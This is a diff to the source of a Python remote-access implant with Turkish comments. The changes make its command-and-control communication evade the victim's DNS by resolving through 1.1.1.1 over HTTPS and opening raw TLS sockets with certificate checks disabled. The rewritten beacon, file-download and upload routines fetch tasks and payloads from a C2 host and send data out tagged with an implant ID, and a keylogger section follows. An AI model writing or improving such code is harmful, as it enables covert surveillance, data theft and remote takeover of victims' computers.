@@ -91,6 +91,79 @@ def system_info():
 
 
 # ---------------- ag ----------------
+_DNS_CACHE = {}   # host -> (ip, zaman)
+
+
+def _doh_resolve(host):
+    """System DNS patlarsa 1.1.1.1'e DOGRUDAN IP'den gidip A kaydini bulur
+    (kurbanin DNS'ine hicbagimli degil)."""
+    try:
+        req = urllib.request.Request(
+            f"https://1.1.1.1/dns-query?name={urllib.parse.quote(host)}"
+            f"&type=A",
+            headers={"accept": "application/dns-json",
+                     "User-Agent": "Mozilla/5.0"})
+        with urllib.request.urlopen(req, timeout=8, context=_ctx()) as r:
+            d = json.loads(r.read().decode())
+        for a in d.get("Answer", []):
+            if a.get("type") == 1:
+                return a.get("data")
+    except Exception:
+        return None
+
+
+def _resolve(host):
+    """DNS + DoH yedegi; sonuc 10 dk cache'lenir."""
+    now = time.time()
+    c = _DNS_CACHE.get(host)
+    if c and now - c[1] < 600:
+        return c[0]
+    ip = None
+    try:
+        ip = socket.gethostbyname(host)
+    except Exception:
+        ip = _doh_resolve(host)
+        if ip:
+            dbg(f"system DNS basarisiz, DoH ile cozuldu: {host} -> {ip}")
+    if ip:
+        _DNS_CACHE[host] = (ip, now)
+        return ip
+    return host   # son care: hostname'i oldugu gibi dene
+
+
+def _https_req(method, path, body=None, headers=None):
+    """C2'ye SNI'li HTTPS istegi (kurbanin DNS'ine bagimli DEGIL)."""
+    ip = _resolve(C2_HOST)
+    raw = socket.create_connection((ip, C2_PORT), timeout=20)
+    ctx = _ctx()
+    s = ctx.wrap_socket(raw, server_hostname=C2_HOST)
+    hdrs = {"Host": f"{C2_HOST}:{C2_PORT}",
+            "User-Agent": "Mozilla/5.0",
+            "Connection": "close"}
+    if body is not None:
+        hdrs["Content-Length"] = str(len(body))
+    if headers:
+        hdrs.update(headers)
+    req = (f"{method} {path} HTTP/1.0\r\n" +
+           "".join(f"{k}: {v}\r\n" for k, v in hdrs.items()) + "\r\n")
+    s.sendall(req.encode())
+    if body is not None:
+        s.sendall(body)
+    data = b""
+    while True:
+        try:
+            ch = s.recv(65536)
+        except socket.timeout:
+            break
+        if not ch:
+            break
+        data += ch
+    s.close()
+    head, _, b = data.partition(b"\r\n\r\n")
+    status = head.split(b"\r\n")[0].decode(errors="replace")
+    return status, b
+
+
 def _ctx():
     c = ssl.create_default_context()
     c.check_hostname = False
@@ -99,33 +172,37 @@ def _ctx():
 
 
 def beacon(payload):
-    """POST /beacon -> donen tasks listesi."""
-    url = f"https://{C2_HOST}:{C2_PORT}/beacon"
+    """POST /beacon -> donen tasks listesi (DNS'siz, SNI'li)."""
     data = json.dumps(payload).encode("utf-8")
-    req = urllib.request.Request(url, data=data, method="POST",
-                                 headers={"Content-Type": "application/json",
-                                          "User-Agent": "Mozilla/5.0"})
-    resp = urllib.request.urlopen(req, timeout=15, context=_ctx())
-    body = resp.read().decode("utf-8", errors="replace")
+    status, body = _https_req("POST", "/beacon", body=data,
+                              headers={"Content-Type": "application/json"})
+    if not status.startswith("HTTP/1.1 200") and \
+            not status.startswith("HTTP/1.0 200"):
+        raise ValueError(f"beacon status: {status}")
     try:
-        return json.loads(body).get("tasks", [])
+        return json.loads(body.decode("utf-8", "replace")).get("tasks", [])
     except Exception:
         return []
 
 
 def https_download(name, dest):
-    url = f"https://{C2_HOST}:{C2_PORT}/file/{urllib.parse.quote(name)}"
-    urllib.request.urlretrieve(url, dest)   # ssl context ile
+    status, body = _https_req("GET", f"/file/{urllib.parse.quote(name)}")
+    if not status.startswith("HTTP/1.1 200") and \
+            not status.startswith("HTTP/1.0 200"):
+        raise ValueError(f"download status: {status}")
+    with open(dest, "wb") as fh:
+        fh.write(body)
     return dest
 
 
 def https_upload(name, data):
-    url = (f"https://{C2_HOST}:{C2_PORT}/upload?"
-           f"name={urllib.parse.quote(name)}&id={implant_id()}")
-    req = urllib.request.Request(url, data=data, method="POST",
-                                 headers={"Content-Type":
-                                          "application/octet-stream"})
-    urllib.request.urlopen(req, timeout=60, context=_ctx())
+    status, _ = _https_req(
+        "POST",
+        f"/upload?name={urllib.parse.quote(name)}&id={implant_id()}",
+        body=data, headers={"Content-Type": "application/octet-stream"})
+    if not (status.startswith("HTTP/1.1 200") or
+            status.startswith("HTTP/1.0 200")):
+        raise ValueError(f"upload status: {status}")
 
 
 # ---------------- keylogger (saf ctypes) ----------------
